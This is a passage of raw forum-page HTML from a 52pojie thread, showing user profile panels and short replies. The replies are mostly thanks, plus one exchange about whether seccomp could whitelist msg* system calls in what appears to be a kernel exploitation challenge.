+<table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_48377465">
+感谢分享，学习</td></tr></table>
+
+
+</div>
+<div id="comment_48377465" class="cm">
+</div>
+
+<div id="post_rate_div_48377465"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="vw50_kfc_pb"><a href="thread-61079-1-1.html" target="_blank"><font color=red>呼吁大家发布原创作品添加吾爱破解论坛标识！</font></a></div></td>
+</tr>
+<tr id="_postposition48377465"></tr>
+<tr>
+<td class="pls"></td>
+<td class="plc" style="overflow:visible;">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=1849189&amp;pid=48377465&amp;hash=016523f8" onclick="ajaxmenu(this, 3000, 1, 0, '43', '');return false;" onmouseover="this.title = ($('review_support_48377465').innerHTML ? $('review_support_48377465').innerHTML : 0) + ' 人 支持'">支持 <span id="review_support_48377465"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" onclick="showWindow('rate', 'forum.php?mod=misc&action=rate&tid=1849189&pid=48377465', 'get', -1);return false;">免费评分</a>
+<a href="javascript:;" onclick="showWindow('miscreport48377465', 'misc.php?mod=report&rtype=post&rid=48377465&tid=1849189&fid=59', 'get', -1);return false;">举报</a>
+</p>
+
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+<td class="plc">
+</td>
+</tr>
+</table>
+</div><div id="post_48382413" ><table id="pid48382413" class="plhin" summary="pid48382413" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="pls" rowspan="2">
+<div id="favatar48382413" class="pls cl favatar">
+<div class="pi">
+<div class="authi"><a href="home.php?mod=space&amp;uid=1923815" target="_blank" rel="nofollow" class="xw1">ideapad</a>
+</div>
+</div>
+<div class="p_pop blk bui card_gender_0" id="userinfo48382413" style="display: none; margin-top: -11px;">
+<div class="m z">
+<div id="userinfo48382413_ma"></div>
+</div>
+<div class="i y">
+<div>
+<strong><a href="home.php?mod=space&amp;uid=1923815" target="_blank" class="xi2">ideapad</a></strong>
+<em>当前离线</em>
+</div><dt>好友</dt><dd><a href="home.php?mod=space&uid=1923815&do=friend&view=me&from=space" target="_blank" class="xi2">0</a></dd>
+<dt>阅读权限</dt><dd>1</dd>
+<span style="color:Blue;"><dt>听众</dt><dd><a href="home.php?mod=follow&do=follower&uid=1923815" target="_blank" class="xi2">1</a></dd>
+<dt>最后登录</dt><dd>2026-1-13</dd>
+<div class="imicn">
+<a href="home.php?mod=space&amp;uid=1923815&amp;do=profile" target="_blank" title="查看详细资料"><img src="https://static.52pojie.cn/static/image/common/userinfo.gif" alt="查看详细资料" /></a>
+</div>
+<div id="avatarfeed"><span id="threadsortswait"></span></div>
+</div>
+</div>
+<div>
+<div class="avatar" onmouseover="showauthor(this, 'userinfo48382413')"><a href="home.php?mod=space&amp;uid=1923815" class="avtm" target="_blank" rel="nofollow"><img src="https://avatar.52pojie.cn/images/noavatar_middle.gif" /></a></div>
+</div>
+<div class="tns xg2"><table cellspacing="0" cellpadding="0"><th><p><a href="home.php?mod=space&uid=1923815&do=thread&type=thread&view=me&from=space" class="xi2">14</a></p>主题</th><th><p><a href="home.php?mod=space&uid=1923815&do=thread&type=reply&view=me&from=space" class="xi2">135</a></p>回帖</th><td><p><a href="home.php?mod=space&uid=1923815&do=profile" class="xi2">-19</a></p>积分</td></table></div>
+<p class="side-group"><em><a href="home.php?mod=spacecp&amp;ac=usergroup&amp;gid=9" target="_blank">身陷囹圄</a></em></p>
+
+<p class="side-star"><span id="g_up48382413" onmouseover="showMenu({'ctrlid':this.id, 'pos':'12!'});"></span></p>
+<div id="g_up48382413_menu" class="tip tip_4" style="display: none;"><div class="tip_horn"></div><div class="tip_c">身陷囹圄, 积分 -19, 距离下一级还需 19 积分</div></div>
+
+
+
+<dl class="pil cl credit-list">
+  <span class="cr-digest" amount="0">
+    <dt>精华</dt>
+    <dd>0</dd>
+  </span>
+  <span class="cr-ext1" amount="0 点">
+    <dt>威望</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext6" amount="5 点">
+    <dt>热心值</dt>
+    <dd>5 点</dd>
+  </span>
+  <span class="cr-ext4" amount="0 点">
+    <dt>悬赏值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-follower">
+    <dt>听众</dt>
+    <dd><a href="home.php?mod=follow&do=follower&uid=1923815" target="_blank" class="xi2">1</a></dd>
+  </span>
+  <span class="cr-ext3" amount="0 点">
+    <dt>贡献值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext2">
+    <dt>吾爱币</dt>
+    <dd>1066 CB</dd>
+  </span>
+  <span class="cr-ext8" amount="2 次">
+    <dt>违规</dt>
+    <dd>2 次</dd>
+  </span>
+  <dt>注册时间</dt>
+  <dd>2022-7-21</dd>
+</dl>
+</div>
+</td>
+<td class="plc">
+<div class="pi">
+<strong>
+<a href="forum.php?mod=redirect&goto=findpost&ptid=1849189&pid=48382413"   id="postnum48382413" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>5</em><sup>#</sup></a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<img class="authicn vm" id="authicon48382413" src="https://static.52pojie.cn/static/image/common/online_member.gif" />
+<span class="res-author"><a href="home.php?mod=space&amp;uid=1923815" target="_blank" class="xi2">ideapad</a>
+</span><em id="authorposton48382413"><span class="poston">发表于</span> 2023-10-28 19:20</em>
+<span class="pipe">|</span>
+<a href="forum.php?mod=viewthread&amp;tid=1849189&amp;page=1&amp;authorid=1923815" rel="nofollow">只看该作者</a>
+</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz">
+<table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_48382413">
+学习一下</td></tr></table>
+
+
+</div>
+<div id="comment_48382413" class="cm">
+</div>
+
+<div id="post_rate_div_48382413"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="vw50_kfc_pb"><a href="https://www.52pojie.cn/thread-69716-1-1.html" target="_blank"><font color=red>如何快速判断一个文件是否为病毒！</font></a></div></td>
+</tr>
+<tr id="_postposition48382413"></tr>
+<tr>
+<td class="pls"></td>
+<td class="plc" style="overflow:visible;">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=1849189&amp;pid=48382413&amp;hash=016523f8" onclick="ajaxmenu(this, 3000, 1, 0, '43', '');return false;" onmouseover="this.title = ($('review_support_48382413').innerHTML ? $('review_support_48382413').innerHTML : 0) + ' 人 支持'">支持 <span id="review_support_48382413"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" onclick="showWindow('rate', 'forum.php?mod=misc&action=rate&tid=1849189&pid=48382413', 'get', -1);return false;">免费评分</a>
+<a href="javascript:;" onclick="showWindow('miscreport48382413', 'misc.php?mod=report&rtype=post&rid=48382413&tid=1849189&fid=59', 'get', -1);return false;">举报</a>
+</p>
+
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+<td class="plc">
+</td>
+</tr>
+</table>
+</div><div id="post_48389698" ><table id="pid48389698" class="plhin" summary="pid48389698" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="pls" rowspan="2">
+<div id="favatar48389698" class="pls cl favatar">
+<div class="pi">
+<div class="authi"><a href="home.php?mod=space&amp;uid=1956880" target="_blank" rel="nofollow" class="xw1">CuteCabbage</a>
+</div>
+</div>
+<div class="p_pop blk bui card_gender_0" id="userinfo48389698" style="display: none; margin-top: -11px;">
+<div class="m z">
+<div id="userinfo48389698_ma"></div>
+</div>
+<div class="i y">
+<div>
+<strong><a href="home.php?mod=space&amp;uid=1956880" target="_blank" class="xi2">CuteCabbage</a></strong>
+<em>当前离线</em>
+</div><dt>好友</dt><dd><a href="home.php?mod=space&uid=1956880&do=friend&view=me&from=space" target="_blank" class="xi2">0</a></dd>
+<dt>阅读权限</dt><dd>10</dd>
+<span style="color:Blue;"><dt>听众</dt><dd><a href="home.php?mod=follow&do=follower&uid=1956880" target="_blank" class="xi2">0</a></dd>
+<dt>最后登录</dt><dd>2026-6-15</dd>
+<div class="imicn">
+<a href="home.php?mod=space&amp;uid=1956880&amp;do=profile" target="_blank" title="查看详细资料"><img src="https://static.52pojie.cn/static/image/common/userinfo.gif" alt="查看详细资料" /></a>
+</div>
+<div id="avatarfeed"><span id="threadsortswait"></span></div>
+</div>
+</div>
+<div>
+<div class="avatar" onmouseover="showauthor(this, 'userinfo48389698')"><a href="home.php?mod=space&amp;uid=1956880" class="avtm" target="_blank" rel="nofollow"><img src="https://avatar.52pojie.cn/images/noavatar_middle.gif" /></a></div>
+</div>
+<div class="tns xg2"><table cellspacing="0" cellpadding="0"><th><p><a href="home.php?mod=space&uid=1956880&do=thread&type=thread&view=me&from=space" class="xi2">3</a></p>主题</th><th><p><a href="home.php?mod=space&uid=1956880&do=thread&type=reply&view=me&from=space" class="xi2">50</a></p>回帖</th><td><p><a href="home.php?mod=space&uid=1956880&do=profile" class="xi2">53</a></p>积分</td></table></div>
+<p class="side-group"><em><a href="home.php?mod=spacecp&amp;ac=usergroup&amp;gid=10" target="_blank">锋芒初露</a></em></p>
+
+<p class="side-star"><span id="g_up48389698" onmouseover="showMenu({'ctrlid':this.id, 'pos':'12!'});"><img src="https://static.52pojie.cn/static/image/common/star_level1.gif" alt="Rank: 1" /></span></p>
+<div id="g_up48389698_menu" class="tip tip_4" style="display: none;"><div class="tip_horn"></div><div class="tip_c">锋芒初露, 积分 53, 距离下一级还需 147 积分</div></div>
+
+
+
+<dl class="pil cl credit-list">
+  <span class="cr-digest" amount="0">
+    <dt>精华</dt>
+    <dd>0</dd>
+  </span>
+  <span class="cr-ext1" amount="2 点">
+    <dt>威望</dt>
+    <dd>2 点</dd>
+  </span>
+  <span class="cr-ext6" amount="6 点">
+    <dt>热心值</dt>
+    <dd>6 点</dd>
+  </span>
+  <span class="cr-ext4" amount="0 点">
+    <dt>悬赏值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-follower">
+    <dt>听众</dt>
+    <dd><a href="home.php?mod=follow&do=follower&uid=1956880" target="_blank" class="xi2">0</a></dd>
+  </span>
+  <span class="cr-ext3" amount="0 点">
+    <dt>贡献值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext2">
+    <dt>吾爱币</dt>
+    <dd>310 CB</dd>
+  </span>
+  <span class="cr-ext8" amount="0 次">
+    <dt>违规</dt>
+    <dd>0 次</dd>
+  </span>
+  <dt>注册时间</dt>
+  <dd>2022-11-11</dd>
+</dl>
+<ul class="xl xl2 o cl">
+<li class="addflw">
+<a href="home.php?mod=spacecp&amp;ac=follow&amp;op=add&amp;hash=016523f8&amp;fuid=1956880" id="followmod_1956880" title="收听TA" class="xi2" onclick="showWindow('followmod', this.href, 'get', 0);">收听TA</a>
+</li>
+</ul>
+</div>
+</td>
+<td class="plc">
+<div class="pi">
+<strong>
+<a href="forum.php?mod=redirect&goto=findpost&ptid=1849189&pid=48389698"   id="postnum48389698" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>6</em><sup>#</sup></a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<img class="authicn vm" id="authicon48389698" src="https://static.52pojie.cn/static/image/common/online_member.gif" />
+<span class="res-author"><a href="home.php?mod=space&amp;uid=1956880" target="_blank" class="xi2">CuteCabbage</a>
+</span><em id="authorposton48389698"><span class="poston">发表于</span> 2023-10-29 22:13</em>
+<span class="pipe">|</span>
+<a href="forum.php?mod=viewthread&amp;tid=1849189&amp;page=1&amp;authorid=1956880" rel="nofollow">只看该作者</a>
+</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz">
+<table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_48389698">
+内核大佬</td></tr></table>
+
+
+</div>
+<div id="comment_48389698" class="cm">
+</div>
+
+<div id="post_rate_div_48389698"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+</td>
+</tr>
+<tr id="_postposition48389698"></tr>
+<tr>
+<td class="pls"></td>
+<td class="plc" style="overflow:visible;">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=1849189&amp;pid=48389698&amp;hash=016523f8" onclick="ajaxmenu(this, 3000, 1, 0, '43', '');return false;" onmouseover="this.title = ($('review_support_48389698').innerHTML ? $('review_support_48389698').innerHTML : 0) + ' 人 支持'">支持 <span id="review_support_48389698"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" onclick="showWindow('rate', 'forum.php?mod=misc&action=rate&tid=1849189&pid=48389698', 'get', -1);return false;">免费评分</a>
+<a href="javascript:;" onclick="showWindow('miscreport48389698', 'misc.php?mod=report&rtype=post&rid=48389698&tid=1849189&fid=59', 'get', -1);return false;">举报</a>
+</p>
+
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+<td class="plc">
+</td>
+</tr>
+</table>
+</div><div id="post_48407726" ><table id="pid48407726" class="plhin" summary="pid48407726" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="pls" rowspan="2">
+<div id="favatar48407726" class="pls cl favatar">
+<div class="pi">
+<div class="authi"><a href="home.php?mod=space&amp;uid=685578" target="_blank" rel="nofollow" class="xw1">Fa1c0n</a>
+</div>
+</div>
+<div class="p_pop blk bui card_gender_1" id="userinfo48407726" style="display: none; margin-top: -11px;">
+<div class="m z">
+<div id="userinfo48407726_ma"></div>
+</div>
+<div class="i y">
+<div>
+<strong><a href="home.php?mod=space&amp;uid=685578" target="_blank" class="xi2">Fa1c0n</a></strong>
+<em>当前离线</em>
+</div><dt>好友</dt><dd><a href="home.php?mod=space&uid=685578&do=friend&view=me&from=space" target="_blank" class="xi2">0</a></dd>
+<dt>阅读权限</dt><dd>10</dd>
+<span style="color:Blue;"><dt>听众</dt><dd><a href="home.php?mod=follow&do=follower&uid=685578" target="_blank" class="xi2">0</a></dd>
+<dt>最后登录</dt><dd>2025-7-10</dd>
+<div class="imicn">
+<a href="home.php?mod=space&amp;uid=685578&amp;do=profile" target="_blank" title="查看详细资料"><img src="https://static.52pojie.cn/static/image/common/userinfo.gif" alt="查看详细资料" /></a>
+</div>
+<div id="avatarfeed"><span id="threadsortswait"></span></div>
+</div>
+</div>
+<div>
+<div class="avatar" onmouseover="showauthor(this, 'userinfo48407726')"><a href="home.php?mod=space&amp;uid=685578" class="avtm" target="_blank" rel="nofollow"><img src="https://avatar.52pojie.cn/images/noavatar_middle.gif" /></a></div>
+</div>
+<div class="tns xg2"><table cellspacing="0" cellpadding="0"><th><p><a href="home.php?mod=space&uid=685578&do=thread&type=thread&view=me&from=space" class="xi2">0</a></p>主题</th><th><p><a href="home.php?mod=space&uid=685578&do=thread&type=reply&view=me&from=space" class="xi2">78</a></p>回帖</th><td><p><a href="home.php?mod=space&uid=685578&do=profile" class="xi2">23</a></p>积分</td></table></div>
+<p class="side-group"><em><a href="home.php?mod=spacecp&amp;ac=usergroup&amp;gid=10" target="_blank">锋芒初露</a></em></p>
+
+<p class="side-star"><span id="g_up48407726" onmouseover="showMenu({'ctrlid':this.id, 'pos':'12!'});"><img src="https://static.52pojie.cn/static/image/common/star_level1.gif" alt="Rank: 1" /></span></p>
+<div id="g_up48407726_menu" class="tip tip_4" style="display: none;"><div class="tip_horn"></div><div class="tip_c">锋芒初露, 积分 23, 距离下一级还需 177 积分</div></div>
+
+
+
+<dl class="pil cl credit-list">
+  <span class="cr-digest" amount="0">
+    <dt>精华</dt>
+    <dd>0</dd>
+  </span>
+  <span class="cr-ext1" amount="0 点">
+    <dt>威望</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext6" amount="0 点">
+    <dt>热心值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext4" amount="0 点">
+    <dt>悬赏值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-follower">
+    <dt>听众</dt>
+    <dd><a href="home.php?mod=follow&do=follower&uid=685578" target="_blank" class="xi2">0</a></dd>
+  </span>
+  <span class="cr-ext3" amount="0 点">
+    <dt>贡献值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext2">
+    <dt>吾爱币</dt>
+    <dd>256 CB</dd>
+  </span>
+  <span class="cr-ext8" amount="0 次">
+    <dt>违规</dt>
+    <dd>0 次</dd>
+  </span>
+  <dt>注册时间</dt>
+  <dd>2017-7-21</dd>
+</dl>
+</div>
+</td>
+<td class="plc">
+<div class="pi">
+<strong>
+<a href="forum.php?mod=redirect&goto=findpost&ptid=1849189&pid=48407726"   id="postnum48407726" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>7</em><sup>#</sup></a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<img class="authicn vm" id="authicon48407726" src="https://static.52pojie.cn/static/image/common/online_member.gif" />
+<span class="res-author"><a href="home.php?mod=space&amp;uid=685578" target="_blank" class="xi2">Fa1c0n</a>
+</span><em id="authorposton48407726"><span class="poston">发表于</span> 2023-10-31 09:22</em>
+<span class="pipe">|</span>
+<a href="forum.php?mod=viewthread&amp;tid=1849189&amp;page=1&amp;authorid=685578" rel="nofollow">只看该作者</a>
+</div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz">
+<table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_48407726">
+感谢大佬的分享，有没有可能从seccomp上下手，把msg*的系统调用加入白名单？</td></tr></table>
+
+
+</div>
+<div id="comment_48407726" class="cm">
+</div>
+
+<div id="post_rate_div_48407726"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+</td>
+</tr>
+<tr id="_postposition48407726"></tr>
+<tr>
+<td class="pls"></td>
+<td class="plc" style="overflow:visible;">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=1849189&amp;pid=48407726&amp;hash=016523f8" onclick="ajaxmenu(this, 3000, 1, 0, '43', '');return false;" onmouseover="this.title = ($('review_support_48407726').innerHTML ? $('review_support_48407726').innerHTML : 0) + ' 人 支持'">支持 <span id="review_support_48407726"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" onclick="showWindow('rate', 'forum.php?mod=misc&action=rate&tid=1849189&pid=48407726', 'get', -1);return false;">免费评分</a>
+<a href="javascript:;" onclick="showWindow('miscreport48407726', 'misc.php?mod=report&rtype=post&rid=48407726&tid=1849189&fid=59', 'get', -1);return false;">举报</a>
+</p>
+
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+<td class="plc">
+</td>
+</tr>
+</table>
+</div><div id="post_48408994" ><table id="pid48408994" class="plhin" summary="pid48408994" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="pls" rowspan="2">
+<div id="favatar48408994" class="pls cl favatar">
+<div class="pi">
+<div class="authi"><a href="home.php?mod=space&amp;uid=1925045" target="_blank" rel="nofollow" class="xw1">peiwithhao</a><a href="home.php?mod=spacecp&amp;ac=profile&amp;op=verify&amp;vid=2" target="_blank"><img src="https://attach.52pojie.cn/common/c8/common_2_verify_icon.gif" class="vm" alt="论坛大牛" title="论坛大牛" /></a>
+
+</div>
+</div>
+<div class="p_pop blk bui card_gender_0" id="userinfo48408994" style="display: none; margin-top: -11px;">
+<div class="m z">
+<div id="userinfo48408994_ma"></div>
+</div>
+<div class="i y">
+<div>
+<strong><a href="home.php?mod=space&amp;uid=1925045" target="_blank" class="xi2">peiwithhao</a></strong>
+<em>当前离线</em>
+</div><dt>好友</dt><dd><a href="home.php?mod=space&uid=1925045&do=friend&view=me&from=space" target="_blank" class="xi2">1</a></dd>
+<dt>阅读权限</dt><dd>35</dd>
+<span style="color:Blue;"><dt>听众</dt><dd><a href="home.php?mod=follow&do=follower&uid=1925045" target="_blank" class="xi2">389</a></dd>
+<dt>最后登录</dt><dd>2026-12-19</dd>
+<div class="imicn">
+<a href="https://www.52pojie.cn/home.php?mod=space&amp;amp;amp;amp;amp;uid=1925045" rel="nofollow noopener" target="_blank" title="查看个人网站"><img src="https://static.52pojie.cn/static/image/common/forumlink.gif" alt="查看个人网站" /></a><a href="home.php?mod=space&amp;uid=1925045&amp;do=profile" target="_blank" title="查看详细资料"><img src="https://static.52pojie.cn/static/image/common/userinfo.gif" alt="查看详细资料" /></a>
+</div>
+<div id="avatarfeed"><span id="threadsortswait"></span></div>
+</div>
+</div>
+<div>
+<div class="avatar" onmouseover="showauthor(this, 'userinfo48408994')"><a href="home.php?mod=space&amp;uid=1925045" class="avtm" target="_blank" rel="nofollow"><img src="https://avatar.52pojie.cn/data/avatar/001/92/50/45_avatar_middle.jpg" onerror="this.onerror=null;this.src='https://avatar.52pojie.cn/images/noavatar_middle.gif'" /></a></div>
+</div>
+<div class="tns xg2"><table cellspacing="0" cellpadding="0"><th><p><a href="home.php?mod=space&uid=1925045&do=thread&type=thread&view=me&from=space" class="xi2">47</a></p>主题</th><th><p><a href="home.php?mod=space&uid=1925045&do=thread&type=reply&view=me&from=space" class="xi2">63</a></p>回帖</th><td><p><a href="home.php?mod=space&uid=1925045&do=profile" class="xi2">4385</a></p>积分</td></table></div>
+<p class="side-group"><em><a href="home.php?mod=spacecp&amp;ac=usergroup&amp;gid=14" target="_blank">独树一帜</a></em></p>
+
+<p class="side-star"><span id="g_up48408994" onmouseover="showMenu({'ctrlid':this.id, 'pos':'12!'});"><img src="https://static.52pojie.cn/static/image/common/star_level3.gif" alt="Rank: 6" /><img src="https://static.52pojie.cn/static/image/common/star_level2.gif" alt="Rank: 6" /></span></p>
+<div id="g_up48408994_menu" class="tip tip_4" style="display: none;"><div class="tip_horn"></div><div class="tip_c">独树一帜, 积分 4385, 距离下一级还需 615 积分</div></div>
+
+
+<p class=xg1><a href="thread-1881511-1-1.html" target="_blank"><img src="static/image/common/2023hy.gif" width="130" height="55" title="2023优秀会员" alt="2023优秀会员" /></a></p>
+<dl class="pil cl credit-list">
+  <span class="cr-digest" amount="14">
+    <dt>精华</dt>
+    <dd>14</dd>
+  </span>
+  <span class="cr-ext1" amount="100 点">
+    <dt>威望</dt>
+    <dd>100 点</dd>
+  </span>
+  <span class="cr-ext6" amount="812 点">
+    <dt>热心值</dt>
+    <dd>812 点</dd>
+  </span>
+  <span class="cr-ext4" amount="0 点">
+    <dt>悬赏值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-follower">
+    <dt>听众</dt>
+    <dd><a href="home.php?mod=follow&do=follower&uid=1925045" target="_blank" class="xi2">389</a></dd>
+  </span>
+  <span class="cr-ext3" amount="0 点">
+    <dt>贡献值</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext2">
+    <dt>吾爱币</dt>
+    <dd>10471 CB</dd>
+  </span>
+  <span class="cr-ext8" amount="0 次">
+    <dt>违规</dt>
+    <dd>0 次</dd>
+  </span>
+  <dt>注册时间</dt>
+  <dd>2022-7-21</dd>
+</dl>
+<ul class="xl xl2 o cl">
+<li class="addflw">
+<a href="home.php?mod=spacecp&amp;ac=follow&amp;op=add&amp;hash=016523f8&amp;fuid=1925045" id="followmod_1925045" title="收听TA" class="xi2" onclick="showWindow('followmod', this.href, 'get', 0);">收听TA</a>
+</li>
+</ul>
+</div>
+</td>
+<td class="plc">
+<div class="pi">
+<strong>
+<a href="forum.php?mod=redirect&goto=findpost&ptid=1849189&pid=48408994"   id="postnum48408994" onclick="setCopy(this.href, '帖子地址复制成功');return false;">
+<em>8</em><sup>#</sup></a>
+</strong>
+<div class="pti">
+<div class="pdbt">
+</div>
+<div class="authi">
+<img class="authicn vm" id="authicon48408994" src="https://static.52pojie.cn/static/image/common/ico_lz.png" />
+<span class="firstauthor">&nbsp;楼主</span><span class="pipe">|</span>
+<span class="res-author"><a href="home.php?mod=space&amp;uid=1925045" target="_blank" class="xi2">peiwithhao</a><a href="home.php?mod=spacecp&amp;ac=profile&amp;op=verify&amp;vid=2" target="_blank"><img src="https://attach.52pojie.cn/common/c8/common_2_verify_icon.gif" class="vm" alt="论坛大牛" title="论坛大牛" /></a>
+
+</span><em id="authorposton48408994"><span class="poston">发表于</span> 2023-10-31 10:15</em>
+<span class="pipe">|</span>
+<a href="forum.php?mod=viewthread&amp;tid=1849189&amp;page=1&amp;authorid=1925045" rel="nofollow">只看该作者</a>
+<span class="pipe">|</span><span class="pje-tag pje-lz">楼主</span></div>
+</div>
+</div><div class="pct"><div class="pcb">
+<div class="t_fsz">
+<table cellspacing="0" cellpadding="0"><tr><td class="t_f" id="postmessage_48408994">
+<div class="quote"><blockquote><font size="2"><a href="https://www.52pojie.cn/forum.php?mod=redirect&amp;goto=findpost&amp;pid=48407726&amp;ptid=1849189" target="_blank"><font color="#999999">Fa1c0n 发表于 2023-10-31 09:22</font></a></font><br />
+感谢大佬的分享，有没有可能从seccomp上下手，把msg*的系统调用加入白名单？</blockquote></div><br />
+很可惜，这里的seccomp按照赛题的环境来看应该是处于受害者服务器上的</td></tr></table>
+
+
+</div>
+<div id="comment_48408994" class="cm">
+</div>
+
+<div id="post_rate_div_48408994"></div>
+</div>
+</div>
+
+</td></tr>
+<tr><td class="plc plm">
+<div class="sign" style="max-height:200px;maxHeightIE:200px;"><a rel="nofollow noopener" href="https://github.com/PeiwithHao" target="_blank"><font color="DeepSkyBlue">我的github主页</font></a><br />
+<img id="aimg_V5Y5q" onclick="zoom(this, this.src, 0, 0, 0)" class="zoom" src="https://imgsrc.baidu.com/forum/pic/item/a6efce1b9d16fdfae2ce0e27f18f8c5495ee7b5d.jpg" onmouseover="img_onmouseoverfunc(this)" onload="thumbImg(this)" border="0" alt="" /></div>
+</td>
+</tr>
+<tr id="_postposition48408994"></tr>
+<tr>
+<td class="pls"></td>
+<td class="plc" style="overflow:visible;">
+<div class="po hin">
+<div class="pob cl">
+<em>
+<a class="replyadd" href="forum.php?mod=misc&amp;action=postreview&amp;do=support&amp;tid=1849189&amp;pid=48408994&amp;hash=016523f8" onclick="ajaxmenu(this, 3000, 1, 0, '43', '');return false;" onmouseover="this.title = ($('review_support_48408994').innerHTML ? $('review_support_48408994').innerHTML : 0) + ' 人 支持'">支持 <span id="review_support_48408994"></span></a>
+</em>
+
+<p>
+<a href="javascript:;" onclick="showWindow('rate', 'forum.php?mod=misc&action=rate&tid=1849189&pid=48408994', 'get', -1);return false;">免费评分</a>
+<a href="javascript:;" onclick="showWindow('miscreport48408994', 'misc.php?mod=report&rtype=post&rid=48408994&tid=1849189&fid=59', 'get', -1);return false;">举报</a>
+</p>
+
+</div>
+</div>
+</td>
+</tr>
+<tr class="ad">
+<td class="pls">
+</td>
+<td class="plc">
+</td>
+</tr>
+</table>
+</div><div id="post_48543064" ><table id="pid48543064" class="plhin" summary="pid48543064" cellspacing="0" cellpadding="0">
+<tr>
+ <td class="pls" rowspan="2">
+<div id="favatar48543064" class="pls cl favatar">
+<div class="pi">
+<div class="authi"><a href="home.php?mod=space&amp;uid=2148461" target="_blank" rel="nofollow" class="xw1">justrandomtest</a>
+</div>
+</div>
+<div class="p_pop blk bui card_gender_0" id="userinfo48543064" style="display: none; margin-top: -11px;">
+<div class="m z">
+<div id="userinfo48543064_ma"></div>
+</div>
+<div class="i y">
+<div>
+<strong><a href="home.php?mod=space&amp;uid=2148461" target="_blank" class="xi2">justrandomtest</a></strong>
+<em>当前离线</em>
+</div><dt>好友</dt><dd><a href="home.php?mod=space&uid=2148461&do=friend&view=me&from=space" target="_blank" class="xi2">0</a></dd>
+<dt>阅读权限</dt><dd>10</dd>
+<span style="color:Blue;"><dt>听众</dt><dd><a href="home.php?mod=follow&do=follower&uid=2148461" target="_blank" class="xi2">0</a></dd>
+<dt>最后登录</dt><dd>2026-1-15</dd>
+<div class="imicn">
+<a href="home.php?mod=space&amp;uid=2148461&amp;do=profile" target="_blank" title="查看详细资料"><img src="https://static.52pojie.cn/static/image/common/userinfo.gif" alt="查看详细资料" /></a>
+</div>
+<div id="avatarfeed"><span id="threadsortswait"></span></div>
+</div>
+</div>
+<div>
+<div class="avatar" onmouseover="showauthor(this, 'userinfo48543064')"><a href="home.php?mod=space&amp;uid=2148461" class="avtm" target="_blank" rel="nofollow"><img src="https://avatar.52pojie.cn/images/noavatar_middle.gif" /></a></div>
+</div>
+<div class="tns xg2"><table cellspacing="0" cellpadding="0"><th><p><a href="home.php?mod=space&uid=2148461&do=thread&type=thread&view=me&from=space" class="xi2">0</a></p>主题</th><th><p><a href="home.php?mod=space&uid=2148461&do=thread&type=reply&view=me&from=space" class="xi2">30</a></p>回帖</th><td><p><a href="home.php?mod=space&uid=2148461&do=profile" class="xi2">3</a></p>积分</td></table></div>
+<p class="side-group"><em><a href="home.php?mod=spacecp&amp;ac=usergroup&amp;gid=10" target="_blank">锋芒初露</a></em></p>
+
+<p class="side-star"><span id="g_up48543064" onmouseover="showMenu({'ctrlid':this.id, 'pos':'12!'});"><img src="https://static.52pojie.cn/static/image/common/star_level1.gif" alt="Rank: 1" /></span></p>
+<div id="g_up48543064_menu" class="tip tip_4" style="display: none;"><div class="tip_horn"></div><div class="tip_c">锋芒初露, 积分 3, 距离下一级还需 197 积分</div></div>
+
+
+
+<dl class="pil cl credit-list">
+  <span class="cr-digest" amount="0">
+    <dt>精华</dt>
+    <dd>0</dd>
+  </span>
+  <span class="cr-ext1" amount="0 点">
+    <dt>威望</dt>
+    <dd>0 点</dd>
+  </span>
+  <span class="cr-ext6" amount="0 点">
